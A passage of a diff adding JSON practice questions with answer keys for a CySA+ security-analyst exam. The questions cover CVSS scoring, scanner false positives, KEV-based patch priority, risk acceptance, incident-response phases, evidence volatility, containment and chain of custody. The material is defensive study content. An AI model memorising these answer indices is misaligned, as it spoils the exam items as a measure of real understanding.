+          "explanation": "PR:L means the attacker needs low-level privileges, here a standard API key, rather than being fully unauthenticated (PR:N) or needing admin (PR:H).",
+          "studyHint": "Privileges Required level."
+        },
+        {
+          "id": "f3",
+          "label": "What do the VC:H/VI:H values measure?",
+          "options": [
+            "Subsequent system impact",
+            "Confidentiality and Integrity impact to the vulnerable system itself, both High",
+            "Availability of the network",
+            "The exploit maturity"
+          ],
+          "correctIndex": 1,
+          "explanation": "In v4.0 the VC/VI/VA metrics rate impact to the vulnerable system; VC:H and VI:H mean High confidentiality and integrity loss on the affected component.",
+          "studyHint": "Vulnerable-system impact group."
+        },
+        {
+          "id": "f4",
+          "label": "How should this 8.7 finding be prioritized?",
+          "options": [
+            "Ignore it; v4.0 scores are advisory",
+            "Treat as High priority: network-reachable with only low privileges and High confidentiality/integrity loss on the vulnerable system",
+            "Lowest priority because SC/SI/SA are None",
+            "Same as an informational finding"
+          ],
+          "correctIndex": 1,
+          "explanation": "An 8.7 High that is network-exploitable with only a standard API key and causes High C/I loss warrants prompt remediation; the None subsequent-system metrics limit blast radius but do not lower the vulnerable-system risk.",
+          "studyHint": "High severity, low-auth, network-reachable, no subsequent impact."
+        }
+      ],
+      "summary": "CVSS v4.0 adds Attack Requirements (AT) and splits vulnerable-system (VC/VI/VA) from subsequent-system (SC/SI/SA) impact. This 8.7 High is network-reachable with low privileges and High C/I loss, so it is high priority.",
+      "studyOnly": true,
+      "reviewStatus": "external-unreviewed",
+      "sourceId": "PBQ-009",
+      "sourceAuthor": "Rizwan Virani",
+      "sourceRevision": "e3c22929f3e05fa9950e725d597e4b0908fbac6d",
+      "sourceURL": "https://github.com/prof-rizwan/cysa-plus/blob/e3c22929f3e05fa9950e725d597e4b0908fbac6d/assets/js/quizEngine.js",
+      "sourceLicense": "CC-BY-NC-SA-4.0",
+      "sourceLicenseURL": "https://creativecommons.org/licenses/by-nc-sa/4.0/",
+      "localLicenseNotice": "docs/licenses/rizwan-cysa-plus-CC-BY-NC-SA-4.0.txt",
+      "sourceChanges": "Converted HTML exhibits and explanations to plain text; kept each complete scenario and individual field answer indices; no upstream code executed."
+    },
+    {
+      "id": "cysa-pbq-rizwan-pbq-010",
+      "kind": "multi-field-exhibit",
+      "track": "cysa",
+      "examCode": "CS0-004",
+      "domain": "Vulnerability Management",
+      "sourceFormat": 2,
+      "title": "False Positive Validation Before Remediation",
+      "brief": "A scanner reported a Critical OpenSSL flaw on a host, but the patch team pushed back. Validate the finding against the actual installed version before opening a change.",
+      "exhibitTitle": "scan://finding vs host evidence",
+      "exhibitText": "Scanner: CVE-2026-0512 OpenSSL < 3.0.14 vulnerable  CVSS 9.1\nScanner detection method: banner/version inference from port 443\nHost evidence: rpm -q openssl => openssl-3.0.16-2.el9 (patched)\nBackported fix: vendor changelog confirms CVE-2026-0512 fixed in 3.0.16-2\nBanner still advertises '3.0.13' due to static build string",
+      "fields": [
+        {
+          "id": "f1",
+          "label": "What is the discrepancy?",
+          "options": [
+            "The host is unpatched and the scanner is right",
+            "The banner reports 3.0.13 but the installed, vendor-patched package is 3.0.16-2",
+            "OpenSSL is not installed",
+            "The CVE does not exist"
+          ],
+          "correctIndex": 1,
+          "explanation": "The scanner inferred vulnerability from a stale banner string, but rpm shows openssl-3.0.16-2 with the CVE fix backported, so the running software is actually patched.",
+          "studyHint": "Compare scanner inference to installed package."
+        },
+        {
+          "id": "f2",
+          "label": "What is a backported patch?",
+          "options": [
+            "A patch that downgrades software",
+            "A security fix applied to an older version branch without changing the displayed upstream version number",
+            "A patch only for new installs",
+            "A rollback of a feature"
+          ],
+          "correctIndex": 1,
+          "explanation": "Enterprise distros backport security fixes into their packaged version (e.g., 3.0.16-2.el9), so banner/version-only scanners can flag a fixed system as vulnerable.",
+          "studyHint": "Vendors fix without bumping the upstream version."
+        },
+        {
+          "id": "f3",
+          "label": "How should this finding be classified?",
+          "options": [
+            "True positive, patch immediately",
+            "False positive: the active package contains the backported fix",
+            "True negative",
+            "Risk acceptance required"
+          ],
+          "correctIndex": 1,
+          "explanation": "Because the installed package already contains the fix, the scanner result is a false positive driven by version-string inference, not an exploitable condition.",
+          "studyHint": "The vulnerability is not actually present."
+        },
+        {
+          "id": "f4",
+          "label": "Best next action?",
+          "options": [
+            "Force a downgrade to clear the alert",
+            "Mark it a validated false positive, document the evidence, and tune the scanner to use authenticated/package-level checks",
+            "Ignore all future OpenSSL findings",
+            "Reimage the host"
+          ],
+          "correctIndex": 1,
+          "explanation": "Document the validation evidence, close it as a false positive, and switch to authenticated/credentialed scanning so version detection reads the real package rather than a banner string.",
+          "studyHint": "Resolve the finding correctly and tune the tool."
+        }
+      ],
+      "summary": "A banner-based scanner flagged patched OpenSSL as vulnerable; rpm proves the CVE was backported into 3.0.16-2. Classify as a validated false positive, document it, and move to authenticated scanning.",
+      "studyOnly": true,
+      "reviewStatus": "external-unreviewed",
+      "sourceId": "PBQ-010",
+      "sourceAuthor": "Rizwan Virani",
+      "sourceRevision": "e3c22929f3e05fa9950e725d597e4b0908fbac6d",
+      "sourceURL": "https://github.com/prof-rizwan/cysa-plus/blob/e3c22929f3e05fa9950e725d597e4b0908fbac6d/assets/js/quizEngine.js",
+      "sourceLicense": "CC-BY-NC-SA-4.0",
+      "sourceLicenseURL": "https://creativecommons.org/licenses/by-nc-sa/4.0/",
+      "localLicenseNotice": "docs/licenses/rizwan-cysa-plus-CC-BY-NC-SA-4.0.txt",
+      "sourceChanges": "Converted HTML exhibits and explanations to plain text; kept each complete scenario and individual field answer indices; no upstream code executed."
+    },
+    {
+      "id": "cysa-pbq-rizwan-pbq-011",
+      "kind": "multi-field-exhibit",
+      "track": "cysa",
+      "examCode": "CS0-004",
+      "domain": "Vulnerability Management",
+      "sourceFormat": 2,
+      "title": "KEV Catalog Drives the Patch Window",
+      "brief": "Two findings compete for an emergency change window. Use the CISA KEV catalog and due-date guidance to decide which gets the emergency patch.",
+      "exhibitTitle": "scan://findings + KEV cross-reference",
+      "exhibitText": "CVE        CVSS  IN-KEV   KEV-DUE      ASSET           EXPOSURE\nX CVE-26-2001  7.2  YES     in 3 days    citrix-adc01    Internet\nY CVE-26-2055  9.4  NO      n/a          intranet-wiki   Internal\nKEV = CISA Known Exploited Vulnerabilities (proven active exploitation)\nOrg policy: KEV items patched by CISA due date regardless of CVSS",
+      "fields": [
+        {
+          "id": "f1",
+          "label": "What does inclusion in the CISA KEV catalog signify?",
+          "options": [
+            "The vendor has retired the product",
+            "The vulnerability has confirmed, active exploitation in the wild",
+            "The CVSS score is always 10",
+            "The CVE is disputed"
+          ],
+          "correctIndex": 1,
+          "explanation": "A CVE in the KEV catalog has reliable evidence of active exploitation in the wild, which is a stronger risk signal than CVSS alone.",
+          "studyHint": "Not theoretical risk."
+        },
+        {
+          "id": "f2",
+          "label": "Which finding takes the emergency window?",
+          "options": [
+            "Y, because CVSS 9.4 is higher",
+            "X, because it is KEV-listed (actively exploited), internet-facing, and due in 3 days",
+            "Neither",
+            "Both equally"
+          ],
+          "correctIndex": 1,
+          "explanation": "X is on an internet-facing appliance, actively exploited (KEV), with a binding 3-day due date; active exploitation and exposure outweigh Y's higher but unexploited CVSS.",
+          "studyHint": "Active exploitation plus a due date and internet exposure."
+        },
+        {
+          "id": "f3",
+          "label": "Why might the lower-CVSS finding be more urgent?",
+          "options": [
+            "KEV status proves real-world exploitation, raising likelihood far above an unexploited higher-CVSS bug",
+            "Lower CVSS always means more urgent",
+            "Internal assets are riskier than internet ones",
+            "CVSS and KEV are unrelated to urgency"
+          ],
+          "correctIndex": 0,
+          "explanation": "CVSS measures potential severity; KEV adds confirmed exploitation likelihood. An actively exploited, internet-exposed 7.2 is more urgent than an unexploited, internal 9.4.",
+          "studyHint": "Likelihood vs. theoretical impact."
+        },
+        {
+          "id": "f4",
+          "label": "What should drive the remediation deadline for X?",
+          "options": [
+            "The next quarterly maintenance window",
+            "The CISA KEV due date mandated by policy (3 days)",
+            "Whenever convenient",
+            "The vendor's marketing schedule"
+          ],
+          "correctIndex": 1,
+          "explanation": "Org policy ties KEV items to the CISA due date regardless of CVSS, so X must be remediated within the 3-day KEV deadline.",
+          "studyHint": "Organizational policy referenced the catalog."
+        }
+      ],
+      "summary": "KEV status means confirmed active exploitation. Internet-facing, KEV-listed CVE-26-2001 (due in 3 days) takes the emergency window over the higher-CVSS but unexploited internal finding.",
+      "studyOnly": true,
+      "reviewStatus": "external-unreviewed",
+      "sourceId": "PBQ-011",
+      "sourceAuthor": "Rizwan Virani",
+      "sourceRevision": "e3c22929f3e05fa9950e725d597e4b0908fbac6d",
+      "sourceURL": "https://github.com/prof-rizwan/cysa-plus/blob/e3c22929f3e05fa9950e725d597e4b0908fbac6d/assets/js/quizEngine.js",
+      "sourceLicense": "CC-BY-NC-SA-4.0",
+      "sourceLicenseURL": "https://creativecommons.org/licenses/by-nc-sa/4.0/",
+      "localLicenseNotice": "docs/licenses/rizwan-cysa-plus-CC-BY-NC-SA-4.0.txt",
+      "sourceChanges": "Converted HTML exhibits and explanations to plain text; kept each complete scenario and individual field answer indices; no upstream code executed."
+    },
+    {
+      "id": "cysa-pbq-rizwan-pbq-012",
+      "kind": "multi-field-exhibit",
+      "track": "cysa",
+      "examCode": "CS0-004",
+      "domain": "Vulnerability Management",
+      "sourceFormat": 2,
+      "title": "Risk Acceptance vs. Remediation Decision",
+      "brief": "A legacy medical device cannot be patched without voiding its certification. Evaluate the metrics and compensating controls to recommend the correct risk treatment.",
+      "exhibitTitle": "scan://finding + asset context",
+      "exhibitText": "CVE-2026-7781  CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H  9.8\nAsset: infusion-pump-fw v2.1 (FDA-certified, vendor patch not available)\nEPSS: 0.04   No public exploit   Network: isolated clinical VLAN\nCompensating controls available: VLAN ACL, no inbound from corp, IDS monitoring\nDecision owner: clinical engineering + CISO sign-off required",
+      "fields": [
+        {
+          "id": "f1",
+          "label": "Why can't standard remediation (patching) be applied?",
+          "options": [
+            "The CVE is a false positive",
+            "No vendor patch exists and patching would void FDA certification of the device",
+            "The asset is not network-connected",
+            "The CVSS is too low to matter"
+          ],
+          "correctIndex": 1,
+          "explanation": "The device has no available vendor patch and altering firmware would void its FDA certification, so traditional patch remediation is not viable.",
+          "studyHint": "Look at the asset constraint."
+        },
+        {
+          "id": "f2",
+          "label": "Which treatment fits when patching is impossible but risk must be reduced?",
+          "options": [
+            "Risk avoidance by deleting the data",
+            "Risk mitigation via compensating controls (segmentation, ACLs, IDS)",
+            "Transfer all risk to the vendor",
+            "Ignore the finding"
+          ],
+          "correctIndex": 1,
+          "explanation": "When you cannot patch, you mitigate by applying compensating controls, here network isolation, ACLs, and IDS monitoring, to reduce the likelihood of exploitation.",
+          "studyHint": "Reduce exposure without altering the device."
+        },
+        {
+          "id": "f3",
+          "label": "What lowers the real-world likelihood here despite CVSS 9.8?",
+          "options": [
+            "The high CVSS itself",
+            "Isolation on a clinical VLAN with no inbound corp access, EPSS 0.04, and no public exploit",
+            "The device being FDA-certified",
+            "Nothing lowers it"
+          ],
+          "correctIndex": 1,
+          "explanation": "Segmentation removes network reachability from untrusted zones, and EPSS 0.04 with no public exploit indicates low near-term exploitation likelihood, sharply reducing residual risk.",
+          "studyHint": "Exposure and exploit availability."
+        },
+        {
+          "id": "f4",
+          "label": "Who must formally accept any residual risk?",
+          "options": [
+            "The vulnerability scanner",
+            "The accountable business/risk owner (e.g., CISO with clinical engineering), documented and time-bound",
+            "The SOC analyst alone",
+            "The device vendor only"
+          ],
+          "correctIndex": 1,
+          "explanation": "Residual risk acceptance is a management decision that must be formally documented, time-bound, and signed off by the accountable risk owner (CISO/clinical engineering), not made unilaterally by an analyst.",
+          "studyHint": "Risk acceptance is a management decision."
+        }
+      ],
+      "summary": "An unpatchable FDA device gets mitigated with compensating controls (VLAN isolation, ACLs, IDS) that cut exposure; the documented, time-bound residual risk is formally accepted by the CISO/clinical engineering owner.",
+      "studyOnly": true,
+      "reviewStatus": "external-unreviewed",
+      "sourceId": "PBQ-012",
+      "sourceAuthor": "Rizwan Virani",
+      "sourceRevision": "e3c22929f3e05fa9950e725d597e4b0908fbac6d",
+      "sourceURL": "https://github.com/prof-rizwan/cysa-plus/blob/e3c22929f3e05fa9950e725d597e4b0908fbac6d/assets/js/quizEngine.js",
+      "sourceLicense": "CC-BY-NC-SA-4.0",
+      "sourceLicenseURL": "https://creativecommons.org/licenses/by-nc-sa/4.0/",
+      "localLicenseNotice": "docs/licenses/rizwan-cysa-plus-CC-BY-NC-SA-4.0.txt",
+      "sourceChanges": "Converted HTML exhibits and explanations to plain text; kept each complete scenario and individual field answer indices; no upstream code executed."
+    },
+    {
+      "id": "cysa-pbq-rizwan-pbq-013",
+      "kind": "multi-field-exhibit",
+      "track": "cysa",
+      "examCode": "CS0-004",
+      "domain": "Incident Response and Management",
+      "sourceFormat": 3,
+      "title": "Identifying the Current IR Phase",
+      "brief": "An incident is unfolding. The team has confirmed malware on three hosts and pulled their network cables, but the malware is still present on disk. Map activities to the IR lifecycle.",
+      "exhibitTitle": "ir://case-2026-0411 status board",
+      "exhibitText": "[DONE] Alert triaged, scope confirmed: 3 infected hosts identified\n[NOW]  Infected hosts disconnected from the network to stop spread\n[PENDING] Remove malware / rebuild hosts\n[PENDING] Restore to production and monitor\n[PENDING] Lessons-learned report\nNIST SP 800-61 phases in play",
+      "fields": [
+        {
+          "id": "f1",
+          "label": "Which IR phase is the [NOW] activity?",
+          "options": [
+            "Detection and Analysis",
+            "Containment",
+            "Eradication",
+            "Recovery"
+          ],
+          "correctIndex": 1,
+          "explanation": "Disconnecting infected hosts to stop the spread is Containment: limiting the incident's impact before removing the threat.",
+          "studyHint": "Disconnecting to stop spread."
+        },
+        {
+          "id": "f2",
+          "label": "The [DONE] triage/scope step belongs to which phase?",
+          "options": [
+            "Preparation",
+            "Detection and Analysis",
+            "Recovery",
+            "Post-incident activity"
+          ],
+          "correctIndex": 1,
+          "explanation": "Triaging the alert and confirming scope is part of Detection and Analysis, where the team validates and characterizes the incident.",
+          "studyHint": "Confirming and characterizing the incident."
+        },
+        {
+          "id": "f3",
+          "label": "What is the correct NEXT phase after containment here?",
+          "options": [
+            "Recovery, restore to production",
+            "Eradication, remove the malware / rebuild the hosts",
+            "Lessons learned",
+            "Re-detection"
+          ],
+          "correctIndex": 1,
+          "explanation": "After containment, Eradication removes the threat (malware removal or host rebuild) before systems can be safely restored in Recovery.",
+          "studyHint": "Malware is still on disk."
+        },
+        {
+          "id": "f4",
+          "label": "Why must eradication precede recovery?",
+          "options": [
+            "Recovery is optional",
+            "Restoring hosts still containing malware would reintroduce the threat into production",
+            "Eradication and recovery are the same step",
+            "Recovery removes malware automatically"
+          ],
+          "correctIndex": 1,
+          "explanation": "Returning a host to production before the malware is removed would reinfect the environment, so eradication must complete first.",
+          "studyHint": "Restoring a still-infected host."
+        }
+      ],
+      "summary": "Per NIST SP 800-61: triage/scope was Detection and Analysis, disconnecting hosts is Containment, and the next phase is Eradication (remove malware/rebuild) before Recovery, since restoring infected hosts would reintroduce the threat.",
+      "studyOnly": true,
+      "reviewStatus": "external-unreviewed",
+      "sourceId": "PBQ-013",
+      "sourceAuthor": "Rizwan Virani",
+      "sourceRevision": "e3c22929f3e05fa9950e725d597e4b0908fbac6d",
+      "sourceURL": "https://github.com/prof-rizwan/cysa-plus/blob/e3c22929f3e05fa9950e725d597e4b0908fbac6d/assets/js/quizEngine.js",
+      "sourceLicense": "CC-BY-NC-SA-4.0",
+      "sourceLicenseURL": "https://creativecommons.org/licenses/by-nc-sa/4.0/",
+      "localLicenseNotice": "docs/licenses/rizwan-cysa-plus-CC-BY-NC-SA-4.0.txt",
+      "sourceChanges": "Converted HTML exhibits and explanations to plain text; kept each complete scenario and individual field answer indices; no upstream code executed."
+    },
+    {
+      "id": "cysa-pbq-rizwan-pbq-014",
+      "kind": "multi-field-exhibit",
+      "track": "cysa",
+      "examCode": "CS0-004",
+      "domain": "Incident Response and Management",
+      "sourceFormat": 3,
+      "title": "Order of Volatility for Evidence Collection",
+      "brief": "Before powering down a compromised host for forensic imaging, the responder must collect evidence in the correct order to preserve the most fragile data first.",
+      "exhibitTitle": "forensics://collection-plan HOST-DB12",
+      "exhibitText": "Sources available to collect:\nA) CPU registers / cache\nB) RAM (running processes, network connections)\nC) Disk / file system\nD) Archived backups / remote logs\nRFC 3227 order-of-volatility applies",
+      "fields": [
+        {
+          "id": "f1",
+          "label": "Which source is MOST volatile and collected first?",
+          "options": [
+            "Disk",
+            "CPU registers / cache",
+            "Backups",
+            "RAM"
+          ],
+          "correctIndex": 1,
+          "explanation": "CPU registers and cache are the most volatile, changing instantly, so per RFC 3227 they are collected first (though in practice RAM capture is the first feasible step).",
+          "studyHint": "Disappears in microseconds."
+        },
+        {
+          "id": "f2",
+          "label": "What is the correct overall order (most to least volatile)?",
+          "options": [
+            "Disk, RAM, registers, backups",
+            "Registers/cache, RAM, disk, backups",
+            "Backups, disk, RAM, registers",
+            "RAM, backups, disk, registers"
+          ],
+          "correctIndex": 1,
+          "explanation": "Order of volatility runs most-to-least fragile: CPU registers/cache, then RAM, then disk/file system, then archival backups and remote logs.",
+          "studyHint": "Registers, memory, disk, archives."
+        },
+        {
+          "id": "f3",
+          "label": "Why capture RAM before imaging the disk?",
+          "options": [
+            "RAM is larger than disk",
+            "Volatile artifacts (running malware, decryption keys, live connections) exist only in memory and vanish on shutdown",
+            "Disk imaging corrupts RAM",
+            "RAM is not evidence"
+          ],
+          "correctIndex": 1,
+          "explanation": "Memory holds ephemeral artifacts, injected code, encryption keys, and active network sessions, that are lost when the system powers off, so it must be captured before the disk image.",
+          "studyHint": "What lives only in memory?"
+        },
+        {
+          "id": "f4",
+          "label": "What documentation must accompany each evidence item?",
+          "options": [
+            "A marketing brief",
+            "A chain-of-custody record (who collected it, when, hashes, handoffs)",
+            "The user's calendar",
+            "Nothing, evidence speaks for itself"
+          ],
+          "correctIndex": 1,
+          "explanation": "Each item needs a chain-of-custody record with collector, timestamps, cryptographic hashes, and every transfer, to prove integrity and preserve admissibility.",
+          "studyHint": "Admissibility and integrity."
+        }
+      ],
+      "summary": "Per RFC 3227 collect most-to-least volatile: CPU registers/cache, RAM, disk, then backups. Capture memory before disk to preserve live malware and keys, and maintain chain of custody with hashes on every item.",
+      "studyOnly": true,
+      "reviewStatus": "external-unreviewed",
+      "sourceId": "PBQ-014",
+      "sourceAuthor": "Rizwan Virani",
+      "sourceRevision": "e3c22929f3e05fa9950e725d597e4b0908fbac6d",
+      "sourceURL": "https://github.com/prof-rizwan/cysa-plus/blob/e3c22929f3e05fa9950e725d597e4b0908fbac6d/assets/js/quizEngine.js",
+      "sourceLicense": "CC-BY-NC-SA-4.0",
+      "sourceLicenseURL": "https://creativecommons.org/licenses/by-nc-sa/4.0/",
+      "localLicenseNotice": "docs/licenses/rizwan-cysa-plus-CC-BY-NC-SA-4.0.txt",
+      "sourceChanges": "Converted HTML exhibits and explanations to plain text; kept each complete scenario and individual field answer indices; no upstream code executed."
+    },
+    {
+      "id": "cysa-pbq-rizwan-pbq-015",
+      "kind": "multi-field-exhibit",
+      "track": "cysa",
+      "examCode": "CS0-004",
+      "domain": "Incident Response and Management",
+      "sourceFormat": 3,
+      "title": "Choosing the Containment Strategy",
+      "brief": "A worm is spreading laterally across a production subnet via SMB. Leadership needs a containment decision that stops spread while preserving forensic evidence and critical services.",
+      "exhibitTitle": "ir://case-2026-0517 containment options",
+      "exhibitText": "Worm spreading SMB(445) across 10.30.0.0/24, 22 hosts infected, 60 clean\nOption 1: Power off all 82 hosts immediately\nOption 2: Block 445 between segments + isolate infected VLAN, keep clean hosts up\nOption 3: Do nothing, continue monitoring\nBusiness: order-entry app on 12 clean hosts must stay available\nGoal: stop spread, preserve evidence, minimize business impact",
+      "fields": [
+        {
+          "id": "f1",
+          "label": "Which containment option best meets all goals?",
+          "options": [
+            "Option 1: power off everything",
+            "Option 2: block SMB between segments and isolate the infected VLAN",
+            "Option 3: keep monitoring only",
+            "Power off only the clean hosts"
+          ],
+          "correctIndex": 1,
+          "explanation": "Segmentation/isolation blocks the SMB propagation path and quarantines infected hosts while keeping clean, business-critical systems online and preserving volatile evidence.",
+          "studyHint": "Stop spread without destroying evidence or all services."
+        },
+        {
+          "id": "f2",
+          "label": "Why is powering off all hosts a poor first choice?",
+          "options": [
+            "It is too slow",
+            "It destroys memory-resident evidence and needlessly takes down clean, business-critical systems",
+            "Worms survive power cycles anyway",
+            "It violates licensing"
+          ],
+          "correctIndex": 1,
+          "explanation": "A mass shutdown erases volatile RAM evidence and causes avoidable outages of clean systems, conflicting with the evidence-preservation and availability goals.",
+          "studyHint": "Volatile evidence and availability."
+        },
+        {
+          "id": "f3",
+          "label": "What distinguishes containment from eradication here?",
+          "options": [
+            "They are identical",
+            "Containment limits/halts spread (segment, isolate); eradication removes the worm and remediates infected hosts",
+            "Eradication happens before containment",
+            "Containment deletes the malware"
+          ],
+          "correctIndex": 1,
+          "explanation": "Containment stops the worm from spreading (network isolation/SMB block), while eradication is the later removal of the malware and cleanup of infected hosts.",
+          "studyHint": "Stopping spread vs. removing the threat."
+        },
+        {
+          "id": "f4",
+          "label": "After isolating, what preserves attribution evidence on infected hosts?",
+          "options": [
+            "Immediately reimage them",
+            "Capture memory and relevant logs with chain of custody before eradication",
+            "Delete logs to save space",
+            "Disable logging"
+          ],
+          "correctIndex": 1,
+          "explanation": "Before eradicating, capture volatile memory and logs under chain of custody so the worm's behavior and source can be analyzed; reimaging first would destroy that evidence.",
+          "studyHint": "Capture before cleanup."
+        }
+      ],
+      "summary": "Segment-and-isolate (block SMB, quarantine the infected VLAN) stops the worm while keeping clean critical hosts up and preserving volatile evidence, then capture memory/logs under chain of custody before eradication.",
+      "studyOnly": true,
+      "reviewStatus": "external-unreviewed",
+      "sourceId": "PBQ-015",
+      "sourceAuthor": "Rizwan Virani",
+      "sourceRevision": "e3c22929f3e05fa9950e725d597e4b0908fbac6d",
+      "sourceURL": "https://github.com/prof-rizwan/cysa-plus/blob/e3c22929f3e05fa9950e725d597e4b0908fbac6d/assets/js/quizEngine.js",
+      "sourceLicense": "CC-BY-NC-SA-4.0",
+      "sourceLicenseURL": "https://creativecommons.org/licenses/by-nc-sa/4.0/",
+      "localLicenseNotice": "docs/licenses/rizwan-cysa-plus-CC-BY-NC-SA-4.0.txt",
+      "sourceChanges": "Converted HTML exhibits and explanations to plain text; kept each complete scenario and individual field answer indices; no upstream code executed."
+    },
+    {
+      "id": "cysa-pbq-rizwan-pbq-016",
+      "kind": "multi-field-exhibit",
+      "track": "cysa",
+      "examCode": "CS0-004",
+      "domain": "Incident Response and Management",
+      "sourceFormat": 3,
+      "title": "Ordering the Recovery Steps",
+      "brief": "Eradication is complete on a set of rebuilt servers. Place the recovery activities in the correct sequence before returning them to full production.",
+      "exhibitTitle": "ir://case-2026-0620 recovery runbook",
+      "exhibitText": "Unordered recovery tasks:\nW) Restore data from known-good (pre-compromise) backups\nX) Validate systems are clean and patched against the exploited flaw\nY) Reconnect to production network with enhanced monitoring\nZ) Monitor for signs of reinfection / attacker return before declaring closed\nGoal: safe return to operations",
+      "fields": [
+        {
+          "id": "f1",
+          "label": "Which step comes FIRST in recovery?",
+          "options": [
+            "Reconnect to production",
+            "Validate systems are clean and patched against the exploited vulnerability",
+            "Monitor for reinfection",
+            "Declare the incident closed"
+          ],
+          "correctIndex": 1,
+          "explanation": "Recovery starts by validating that rebuilt systems are clean and the exploited vulnerability is patched, otherwise you risk restoring an exploitable host.",
+          "studyHint": "Confirm clean before trusting the host."
+        },
+        {
+          "id": "f2",
+          "label": "Why restore from PRE-compromise backups specifically?",
+          "options": [
+            "They are smaller",
+            "Backups taken after compromise may contain malware or attacker artifacts",
+            "Pre-compromise backups are faster to restore",
+            "It does not matter which backup is used"
+          ],
+          "correctIndex": 1,
+          "explanation": "Backups created after the intrusion could reintroduce malware, web shells, or tampered data, so you must restore from a known-good point predating the compromise.",
+          "studyHint": "Backup timing matters."
+        },
+        {
+          "id": "f3",
+          "label": "What is the correct order of the four tasks?",
+          "options": [
+            "Y, W, X, Z",
+            "X, W, Y, Z",
+            "Z, Y, W, X",
+            "W, X, Y, Z"
+          ],
+          "correctIndex": 1,
+          "explanation": "Validate/patch (X), restore good data (W), reconnect with enhanced monitoring (Y), then continue monitoring for reinfection (Z) before closing the incident.",
+          "studyHint": "Validate, restore, reconnect, monitor."
+        },
+        {
+          "id": "f4",
+          "label": "Why keep enhanced monitoring after reconnecting?",
+          "options": [
+            "To satisfy auditors only",
+            "To detect reinfection or the attacker's return, confirming eradication actually held",
+            "Monitoring is required by the vendor",
+            "To slow the network down"
+          ],
+          "correctIndex": 1,
+          "explanation": "Heightened monitoring after restoration verifies the threat is truly gone and quickly catches any attacker re-entry before the incident can be declared closed.",
+          "studyHint": "Attackers often return."
+        }
+      ],
+      "summary": "Recovery order: validate/patch systems, restore from known-good pre-compromise backups, reconnect with enhanced monitoring, then watch for reinfection before closing. Post-compromise backups risk reintroducing the threat.",
+      "studyOnly": true,
+      "reviewStatus": "external-unreviewed",
+      "sourceId": "PBQ-016",
+      "sourceAuthor": "Rizwan Virani",
+      "sourceRevision": "e3c22929f3e05fa9950e725d597e4b0908fbac6d",
+      "sourceURL": "https://github.com/prof-rizwan/cysa-plus/blob/e3c22929f3e05fa9950e725d597e4b0908fbac6d/assets/js/quizEngine.js",
+      "sourceLicense": "CC-BY-NC-SA-4.0",
+      "sourceLicenseURL": "https://creativecommons.org/licenses/by-nc-sa/4.0/",
+      "localLicenseNotice": "docs/licenses/rizwan-cysa-plus-CC-BY-NC-SA-4.0.txt",
+      "sourceChanges": "Converted HTML exhibits and explanations to plain text; kept each complete scenario and individual field answer indices; no upstream code executed."
+    },
+    {
+      "id": "cysa-pbq-rizwan-pbq-017",
+      "kind": "multi-field-exhibit",
+      "track": "cysa",
+      "examCode": "CS0-004",
+      "domain": "Incident Response and Management",
+      "sourceFormat": 3,
+      "title": "Chain of Custody and Evidence Handling",
+      "brief": "A laptop is seized as evidence in a suspected insider data theft. Establish proper evidence-handling so the findings hold up if the matter goes to litigation.",
+      "exhibitTitle": "forensics://evidence intake EV-2026-118",
+      "exhibitText": "Item: ThinkPad X1, S/N R9K22; seized 2026-06-22 14:05 by analyst K. Ruiz\nAction needed: create forensic image before any analysis\nOriginal disk SHA-256: 4f1c...e09a (recorded at acquisition)\nStorage: tamper-evident bag, locked evidence safe\nEvery transfer must be logged with date/time/handler/signature",
+      "fields": [
+        {
+          "id": "f1",
+          "label": "Analysis should be performed on what?",
+          "options": [
+            "The original disk directly",
+            "A verified forensic (bit-for-bit) image, leaving the original untouched",
+            "A summary screenshot",
+            "A cloud copy of selected files"
+          ],
+          "correctIndex": 1,
+          "explanation": "Forensic analysis is done on a verified bit-for-bit image so the original evidence remains pristine and unaltered for the record and any re-examination.",
+          "studyHint": "Never the original."
+        },
+        {
+          "id": "f2",
+          "label": "What does the SHA-256 hash provide?",
+          "options": [
+            "Faster imaging",
+            "Integrity verification: proves the image matches the original and was not altered",
+            "Encryption of the disk",
+            "Compression of evidence"
+          ],
+          "correctIndex": 1,
+          "explanation": "Hashing the original at acquisition and the image afterward proves they are identical, establishing evidence integrity that the data was not modified.",
+          "studyHint": "Comparing before and after."
+        },
+        {
+          "id": "f3",
+          "label": "What must the chain-of-custody log capture for every handoff?",
+          "options": [
+            "Only the final analyst's name",
+            "Date/time, who handled it, what was done, and signatures for each transfer",
+            "The laptop's price",
+            "The suspect's password"
+          ],
+          "correctIndex": 1,
+          "explanation": "Chain of custody documents every person who possessed the evidence, when, what they did, and signed handoffs, demonstrating continuous, accountable control.",
+          "studyHint": "Accountability of possession."
+        },
+        {
+          "id": "f4",
+          "label": "Why does rigorous chain of custody matter?",
+          "options": [
+            "It speeds up imaging",
+            "It preserves the evidence's integrity and admissibility in legal proceedings",
+            "It is only an internal formality",
+            "It encrypts the evidence"
+          ],
+          "correctIndex": 1,
+          "explanation": "An unbroken, documented chain of custody is required to demonstrate the evidence is authentic and untampered, which is essential for it to be admissible in court.",
+          "studyHint": "Think litigation and admissibility."
+        }
+      ],
+      "summary": "Image the disk bit-for-bit and analyze the copy, verify integrity with SHA-256 hashes, store in tamper-evident packaging, and log every signed transfer so the evidence stays intact and admissible in litigation.",
+      "studyOnly": true,
+      "reviewStatus": "external-unreviewed",
+      "sourceId": "PBQ-017",
+      "sourceAuthor": "Rizwan Virani",
+      "sourceRevision": "e3c22929f3e05fa9950e725d597e4b0908fbac6d",
+      "sourceURL": "https://github.com/prof-rizwan/cysa-plus/blob/e3c22929f3e05fa9950e725d597e4b0908fbac6d/assets/js/quizEngine.js",
+      "sourceLicense": "CC-BY-NC-SA-4.0",
+      "sourceLicenseURL": "https://creativecommons.org/licenses/by-nc-sa/4.0/",
+      "localLicenseNotice": "docs/licenses/rizwan-cysa-plus-CC-BY-NC-SA-4.0.txt",
+      "sourceChanges": "Converted HTML exhibits and explanations to plain text; kept each complete scenario and individual field answer indices; no upstream code executed."
+    },
+    {
+      "id": "cysa-pbq-rizwan-pbq-018",
+      "kind": "multi-field-exhibit",
+      "track": "cysa",
+      "examCode": "CS0-004",
+      "domain": "Incident Response and Management",
+      "sourceFormat": 3,
+      "title": "Stakeholder Communication and Reporting",
+      "brief": "A confirmed breach exposed customer PII. The IR lead must coordinate the right notifications and reporting obligations during and after the incident.",
+      "exhibitTitle": "ir://case-2026-0703 comms plan",
